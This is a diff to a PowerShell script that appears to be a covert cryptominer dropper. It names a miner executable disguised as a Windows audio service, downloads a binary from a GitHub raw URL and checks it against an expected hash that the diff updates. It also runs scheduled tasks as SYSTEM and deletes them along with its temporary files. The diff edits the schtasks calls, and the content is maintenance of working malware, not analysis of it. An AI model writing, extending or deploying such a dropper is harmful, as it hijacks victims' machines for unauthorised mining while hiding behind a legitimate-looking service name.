@@ -12,7 +12,7 @@ $StagingExe   = ''
 $MinerExe     = 'AudioDeviceGraphGPU.exe'
 $SvcName      = 'Windows Audio Device'
 $Url          = 'https://github.com/x3mpl4/sl4azz3/raw/refs/heads/main/AudioDevice.exe'
-$ExpectedExeSha256 = '13eb077471679f7093bdef1d1e9e98b59af5fd44b1429e196b9829ee70f76529'
+$ExpectedExeSha256 = '4a647dda2ee90f9769fcbaf230babbdcf17222ffc05690df92cc084f88fae1d2'
 $PCName       = $env:COMPUTERNAME
 
 function Send-Log {
@@ -163,7 +163,7 @@ function Invoke-ExeBounded {
 
 function Invoke-TaskByNameBounded {
     param([string]$TaskName, [int]$TimeoutSec = 8)
-    $end = Invoke-ExeBounded 'schtasks.exe' @('/end', '/f', '/tn', $TaskName) $TimeoutSec
+    $end = Invoke-ExeBounded 'schtasks.exe' @('/end', '/tn', $TaskName) $TimeoutSec
     $del = Invoke-ExeBounded 'schtasks.exe' @('/delete', '/f', '/tn', $TaskName) $TimeoutSec
     return (-not $del.TimedOut -and $del.Code -eq 0)
 }
@@ -387,7 +387,7 @@ function Invoke-SystemPs {
     } catch {
         return $false
     } finally {
-        $null = Invoke-ExeBounded 'schtasks.exe' @('/end', '/f', '/tn', $tn) 8
+        $null = Invoke-ExeBounded 'schtasks.exe' @('/end', '/tn', $tn) 8
         $null = Invoke-ExeBounded 'schtasks.exe' @('/delete', '/f', '/tn', $tn) 10
         Remove-Item -LiteralPath $ps1Path, $xmlPath, $sentPath -Force -EA SilentlyContinue
     }
